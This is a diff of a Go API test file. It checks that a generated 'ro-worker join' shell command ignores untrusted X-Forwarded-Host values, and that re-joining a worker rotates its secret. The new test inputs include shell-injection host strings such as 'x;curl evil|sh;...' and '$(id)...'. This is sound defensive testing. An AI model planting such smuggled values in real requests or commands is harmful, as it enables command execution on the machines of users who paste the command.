@@ -2,6 +2,7 @@ package api_test
 
 import (
 	"net/http"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -41,7 +42,7 @@ func (e *env) revoke(t *testing.T, token, workerID string) int {
 }
 
 func TestJoinCodeCommandUsesTheRequestHost(t *testing.T) {
-	e := newEnv(t, envOptions{})
+	e := newEnv(t, envOptions{origins: []string{"ro.example.com", "*.example.net"}})
 	tok := e.signIn(t)
 	host := strings.TrimPrefix(e.srv.URL, "http://")
 
@@ -56,6 +57,14 @@ func TestJoinCodeCommandUsesTheRequestHost(t *testing.T) {
 	c = e.newCode(t, tok, "X-Forwarded-Host", "ro.example.com")
 	if want := "ro-worker join --server https://ro.example.com --code " + c.Code; c.Command != want {
 		t.Errorf("proxied command = %q, want %q", c.Command, want)
+	}
+	// A forwarded host RO_WEB_ORIGINS does not allow, or that is not a plain
+	// host, is ignored: the command is pasted into a shell.
+	for _, fwd := range []string{"evil.example.org", "x;curl evil|sh;.example.net", "a b.example.net", "$(id).example.net"} {
+		c = e.newCode(t, tok, "X-Forwarded-Host", fwd)
+		if want := "ro-worker join --server https://" + host + " --code " + c.Code; c.Command != want {
+			t.Errorf("X-Forwarded-Host %q: command = %q, want %q", fwd, c.Command, want)
+		}
 	}
 }
 
@@ -79,6 +88,15 @@ func TestJoinAndRevoke(t *testing.T) {
 	}
 	if got := e.get(t, a, "/api/v1/workers/"+id, nil); got != http.StatusOK {
 		t.Errorf("A cannot see the worker it joined: %d", got)
+	}
+
+	// Re-joining issues a new secret and revokes the old one, so a connection
+	// still holding the old secret is closed.
+	if got := e.join(t, e.newCode(t, a).Code, id, &joined); got != http.StatusOK {
+		t.Fatalf("re-join = %d, want 200", got)
+	}
+	if got := e.conns.list(); !slices.Contains(got, id) {
+		t.Errorf("disconnected after re-join: %v, want %s", got, id)
 	}
 
 	if got := e.join(t, e.newCode(t, b).Code, id, &p); got != http.StatusForbidden {
